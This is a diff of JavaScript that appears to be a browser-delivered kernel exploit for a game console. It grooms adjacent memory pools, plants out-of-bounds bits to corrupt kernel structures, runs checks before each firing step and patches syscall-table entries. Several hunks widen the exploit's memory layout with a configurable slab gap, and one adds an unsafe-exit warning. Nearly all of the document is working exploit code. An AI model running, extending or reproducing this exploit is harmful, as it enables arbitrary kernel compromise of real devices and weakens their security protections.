-              + "lvl1 at qword 0x1001 bit 1 -- both as in every proven fire)",
+              + "lvl1 at qword 0x1001 bit 1 -- both as in every proven fire)"
+              + (r.E_search.mode ? ("; chosen via " + r.E_search.mode
+                 + (SLABS > 1 ? (" with V at A+" + SLABS + "*0x14000") : "")) : ""),
     search: r.E_search, live_free_confirmed: r.E_live_free_confirm,
     NEED_blocks: NEED,
     ORD0: Z < 0 ? null : h32(ORD0),
     gate_lands: Z < 0 ? null : ("A+0x" + (0x8278 + idxA*8).toString(16)
-              + " -> V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
+              + " -> V+0x" + (0x8278 + idxA*8 - SLABS*0x14000).toString(16)
               + "  (want 0x" + (0x70 + q*8).toString(16) + ")"),
     triple: { desc: h32(DESC_W), idx: h32(IDX_W), bit: h32(BIT_W),
       lands: "V+0x" + (0x8278 + IDX_W*8).toString(16)
@@ -893,9 +1390,19 @@
       destructor_ignores_activeB: "82627dea reads only pool+0x48 and pool+0x4C" },
     pairs: PR, gates_free: gFree + "/" + NP,
     f1_window:      Z >= 0,
-    f2_island:      Z >= 0 && idxA <= IDX_CEIL && idxA >= IDX_FLOOR,
-    f2_gate_lvl1_path: Z >= 0 && (idxA >>> 6) === 0x60,
-    f2_vtree_path:     Z >= 0 && (q >>> 6) === 1,
+    f2_island:      Z >= 0 && q >= 1 && q <= 0xFFF
+                    && SLABS >= 1 && SLABS <= MAX_SLABS
+                    && idxA >= 0x17C0 && idxA < 0x40000
+                    && (0x70 + q * 8 + 8) <= 0x8070,
+    f2_gate_lvl1_path: Z >= 0
+                    && (0x8278 + (0x1000 + (idxA >>> 6)) * 8) >= 0x10480
+                    && (0x8278 + (0x1000 + (idxA >>> 6)) * 8) < 0x14000
+                    && (idxA >>> 12) < 64
+                    && (0x8278 + 0x1040 * 8) < 0x10480,
+    f2_vtree_path:  Z >= 0 && q >= 1 && q <= 0xFFF
+                    && (0x1000 + (q >>> 6)) <= 0x103F
+                    && (q >>> 6) < 64,
+    f2_proven_path: Z >= 0 && (idxA >>> 6) === 0x60 && (q >>> 6) === 1,
     f2_path_detail: Z < 0 ? null
       : ("gate lvl1 -> A+0x" + (0x8278 + (0x1000 + (idxA >>> 6)) * 8).toString(16)
          + ", gate lvl2 -> A+0x" + (0x8278 + 0x1040 * 8).toString(16)
@@ -904,7 +1411,7 @@
     f3_qword:       Z >= 0 && ((Z + 11) >>> 6) === q,
     f4_above_run:   Z >= 0 && Z >= R0,
     f5_prime_hi:    Z >= 0 && ((Z + 9) & 63) > ((Z + 7) & 63),
-    f6_gate_lands:  Z >= 0 && (0x8278 + idxA*8 - 0x14000) === (0x70 + q*8),
+    f6_gate_lands:  Z >= 0 && (0x8278 + idxA*8 - SLABS*0x14000) === (0x70 + q*8),
     f7_any_gate:    gFree > 0,
     // the old f13 demanded forged k < W's real leaf qword. W now holds no real
     // free bit at all, so the bound is purely W's object, checked three ways.
@@ -955,9 +1462,15 @@
   r.E_all_assertions = okA;
   if (!okA) { CK("HALT", "assertion failed, nothing fired, R0=" + h32(R0));
     callAddr(WANT[6].addr, dfd);
-    r.HALTED = "assertion failed -- NOTHING fired, no pool opened"; return r; }
+    r.HALTED = r.E_plan_impossible
+      ? ("no valid DMEM plan on this map (prime and gate regions do not overlap)"
+         + (_proDmemDeclined
+            ? "; Pro DMEM test was declined -- run again and accept the dialog, or reboot/close the game"
+            : "; run again and accept the Pro DMEM test dialog, or reboot/close the game"))
+      : "assertion failed -- NOTHING fired, no pool opened"; return r; }
   CK("PLAN-OK", "q=" + h32(q) + " Z=" + h32(Z) + " idxA=" + h32(idxA)
-     + " ORD0=" + h32(ORD0) + " gates " + gFree + "/" + NP);
+     + " ORD0=" + h32(ORD0) + " gates " + gFree + "/" + NP
+     + (SLABS > 1 ? (" slabs=" + SLABS) : ""));
 
   // ========================== helpers ================================
   var CNT = alloc(0x20);
@@ -1363,20 +1876,32 @@
       row.groom = "shared run of " + gpool.length + " pools, NONE closed "
                 + "-- A/V/W come from fresh ascending slab space";
 
-      // three pools, opened back to back, so the qcache hands out adjacent slots
+      // pools opened back to back so the qcache hands out adjacent slabs:
+      // A, then (SLABS-1) untouched fillers, then V, then W. For SLABS=1
+      // this is the proven A/V/W triple; for SLABS>1 V sits SLABS*0x14000
+      // above A while W stays one slab above V.
       var Afd = callAddr(WANT[653].addr, 0).i32|0;
+      var gapFds = [];
+      for (var dg = 0; dg < SLABS - 1; dg++) {
+        var dfd2 = callAddr(WANT[653].addr, 0).i32|0;
+        if (dfd2 < 0) break;
+        gapFds.push(dfd2);
+      }
       var Vfd = callAddr(WANT[653].addr, 0).i32|0;
       var Wfd = callAddr(WANT[653].addr, 0).i32|0;
-      row.fds = { A: Afd, V: Vfd, W: Wfd };
+      row.fds = { A: Afd, V: Vfd, W: Wfd, gap: gapFds };
       // pushed in reverse so the teardown walks the run from the top down,
       // which frees a slab only after the slab above it is already gone.
       if (Wfd >= 0) pools.push(Wfd);
       if (Vfd >= 0) pools.push(Vfd);
+      for (var dgi = gapFds.length - 1; dgi >= 0; dgi--) pools.push(gapFds[dgi]);
       if (Afd >= 0) pools.push(Afd);
-      if (Afd < 0 || Vfd < 0 || Wfd < 0) { row.SKIP = "a pool did not open";
+      if (Afd < 0 || gapFds.length !== SLABS - 1 || Vfd < 0 || Wfd < 0) {
+        row.SKIP = "a pool did not open";
         CK("PAIR-SKIP", "pair " + P.pair + " pool open failed"); rows.push(row); continue; }
       row.W_empty = cnt(Wfd);
       CK("POOLS", "pair " + P.pair + " A=" + Afd + " V=" + Vfd + " W=" + Wfd
+         + (SLABS > 1 ? (" gap=" + gapFds.length + " [" + gapFds.join(",") + "]") : "")
          + " W counters " + row.W_empty);
 
       row.prime = { blk: P.Vprime, bit: P.Vprimebit };
@@ -1425,7 +1950,7 @@
 
       CK("GATE-IMPORT", "pair " + P.pair + " OOB import H=" + P.Hgate
          + " -> A+0x" + (0x8278 + idxA*8).toString(16)
-         + " = V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
+         + " = V+0x" + (0x8278 + idxA*8 - SLABS*0x14000).toString(16)
          + " bit " + P.M1bit);
       row.gate_oob = imp(Afd, P._Jgate, 1);
       row.A_cnt_after_gate = cnt(Afd);
@@ -1447,7 +1972,8 @@
         CK("PAIR-SKIP", "pair " + P.pair + " V mmap failed"); rows.push(row); continue; }
       CK("V-654", "pair " + P.pair + " about to 654 V at " + vm.raw
          + " len 0x" + (NORD * 0x10000).toString(16)
-         + " -- this consumes the planted bit if V is at A+0x14000");
+         + " -- this consumes the planted bit if V is at A+0x"
+         + (SLABS * 0x14000).toString(16));
       row.V.map654 = callAddr(WANT[654].addr, vm.va, NORD * 0x10000,
                               3, PROT, 0).i32|0;
       if (row.V.map654 !== 0) row.V.errno654 = E();
@@ -1477,14 +2003,16 @@
          + " GATE=" + row.GATE);
       rows.push(row);
       if (row.GATE) WIN = { i: ii, Afd: Afd, Vfd: Vfd, Wfd: Wfd,
-                            Ava: am.va, Vva: vm.va };
+                            Gap: gapFds, Ava: am.va, Vva: vm.va };
     }
     out.F_pairs = rows;
     out.F_GATE = WIN === null ? null : { pair: PR[WIN.i].pair,
-      close_order: PR[WIN.i].close_order, fds: { A: WIN.Afd, V: WIN.Vfd, W: WIN.Wfd },
+      close_order: PR[WIN.i].close_order, fds: { A: WIN.Afd, V: WIN.Vfd, W: WIN.Wfd,
+        gap: WIN.Gap },
       Ava: hx(WIN.Ava.hi, WIN.Ava.lo), Vva: hx(WIN.Vva.hi, WIN.Vva.lo) };
     out.F_reading = WIN === null
-      ? "no pair reached GATE: neither polarity put V at A+0x14000. Nothing "
+      ? "no pair reached GATE: neither polarity put V at A+0x"
+        + (SLABS * 0x14000).toString(16) + ". Nothing "
       + "beyond the one-bit plants was written, and no 826289E0 was driven."
       : "GATE PASSED on pair " + PR[WIN.i].pair + " (" + PR[WIN.i].close_order
       + " close). [V+0x138] is the page A maps at Ava+0, so 826289E0 now takes "
@@ -1568,6 +2096,7 @@
     // ===================== THE TRIPLE PROBE ==========================
     if (WIN !== null) {
       keep.push(WIN.Afd); keep.push(WIN.Vfd); keep.push(WIN.Wfd);
+      for (var kg = 0; kg < WIN.Gap.length; kg++) keep.push(WIN.Gap[kg]);
       var TP = { desc: h32(DESC_W),
         aim: "V+0x" + (0x8278 + IDX_W*8).toString(16) + " = W+0x50, bit 63 "
            + "= bit 31 of activeB; the destructor never reads activeB",
@@ -3339,7 +3868,7 @@
                 var KPRE = {"d1179403647":[0],"d3509882184":[1],"d2370306368":[2],"d139962":[3],"d1962902856":[4],"d2582118400":[5],"d1779797320":[6],"d1291815244":[7],"d2303262719":[8],"d2202604291":[9],"d3118997739":[10],"d251723776":[11],"d3850979413":[12,18,26,39,57,63,73,96],"d3054453019":[13],"d1977634107":[14],"d3277651968":[15],"d3054446656":[16],"d54589056":[17],"d3358887240":[19],"d4270410983":[20],"d3719954546":[21],"d1150944649":[22],"d2893525069":[23],"d822083609":[24],"d1208716104":[25],"d138448200":[27],"d814434304":[28],"d4130406400":[29],"d2303459328":[30],"d251984003":[31],"d2512054518":[32],"d166199408":[33],"d276113496":[34],"d1208541889":[35],"d1832226120":[36],"d1092580544":[37],"d280213760":[38],"d3343499357":[40],"d1291290956":[41],"d166262321":[42],"d3204476411":[43],"d3641019720":[44],"d4294967088":[45],"d2022033152":[46],"d3120562176":[47],"d4172746691":[48],"d3362342914":[49],"d2370371583":[50],"d2336751616":[51],"d3247000063":[52],"d88902977":[53],"d1090519041":[54],"d678986568":[55],"d3296937999":[56],"d3158439760":[58],"d2088600385":[59],"d4089825620":[60],"d2696446975":[61],"d10430":[62],"d3506429833":[64],"d1040187390":[65],"d1170223429":[66],"d1170813426":[67],"d3119051401":[68],"d3892314113":[69],"d813663041":[70],"d2315536008":[71],"d447":[72],"d55052482":[74],"d1912797827":[75],"d4270410944":[76],"d1207985768":[77],"d1581342017":[78],"d22722063":[79],"d7096":[80],"d148":[81],"d2425393362":[82],"d807683209":[83],"d3099034763":[84],"d1208912713":[85],"d3380954416":[86],"d648":[87],"d729137285":[88],"d2692814912":[89],"d265309499":[90],"d153980236":[91],"d3229941780":[92],"d5":[93],"d1259450":[94],"d3898":[95],"d33852692":[97],"d3704068":[98],"d549028710":[99],"d4203302134":[100],"d3938782443":[101],"d3224492681":[102],"d2534772040":[103],"d4035807596":[104],"d7352":[105],"d268433031":[106],"d1073789951":[107],"d3649652992":[108],"d11141119":[109],"d2302760564":[110],"d3237364223":[111],"d251773430":[112],"d959810376":[113],"d1290242380":[114],"d3345350656":[115],"d1963034952":[116],"d3924295680":[117],"d3893327103":[118],"d2302998409":[119],"d3905117534":[120],"d12564736":[121],"d1946288003":[122],"d4194495":[123],"d3224436828":[124],"d76366335":[125],"d2370180037":[126],"d1443797765":[127]};
                 var KX_KPB = 0, kHit = null, kProbed = 0, kT0 = Date.now();
                 (function(){
-                  // Batch size is derived from the live NORD descriptor budget
+				  // Batch size is derived from the live NORD descriptor budget
                   // and remaining VA capacity. The old fixed 200-page batch
                   // needs 305 descriptors, so it fails when NORD is smaller.
                   // Count exactly the same L2/L1/leaf/freeB entries as reaim().
@@ -3373,8 +3902,10 @@
                     var r0 = kNext * STRIDE, ds = [], ps = [];
                     for (var j = 0; j < take; j++) {
                       var ph = r0 + j * STRIDE;
+											 
                       ps.push(ph); ds.push(dOf(ph));
                     }
+										  
                     kRounds++;
                     var needSlots = huntDescNeed(r0, take);
                     CK("KX0-HUNT-BATCH", "start " + h32(r0) + " pages " + take
@@ -3404,7 +3935,7 @@
                         break;
                       }
                     }
-                    kNext += take;
+					kNext += take;
                   }
                 })();
                 CK("KX0-HUNT", kProbed + " pages probed on a 2 MiB grid "
@@ -3590,7 +4121,7 @@
                 RA.KXW = { rows: [], ok: false };
                 var SYSENT_RVAS = { "17837440": 1, "17837448": 1,
                                     "17837484": 1 };
-                if (RA.KX.alreadyPatchedAll) {
+				if (RA.KX.alreadyPatchedAll) {
                   // The text sites already contain the post-patch bytes.
                   // Do not run the stock-only write path again. Verify the
                   // live syscall table and every patch site before allowing
@@ -4047,7 +4578,11 @@
 
   srRun(srLeft, "post-teardown");
 
+  try { window.__SR_SAFE = !!sr.SAFE; window.__SR = sr; } catch (srFinalErr) { }
   r.Z = out; r.Z_teardown = td;
+  if (sr.SAFE === false && sr.VERDICT !== "NOT-RUN")
+    r.HALTED = "unsafe exit: " + (sr.HALT || sr.VERDICT)
+      + "; do not close the browser or kill the page process";
   CK("END", "fire BH complete, GATE=" + (out.F_GATE ? "pass" : "none")
      + " TRIPLE=" + (out.G_triple ? out.G_triple.TRIPLE : "n/a")
      + " SAFE-RELEASE=" + sr.VERDICT
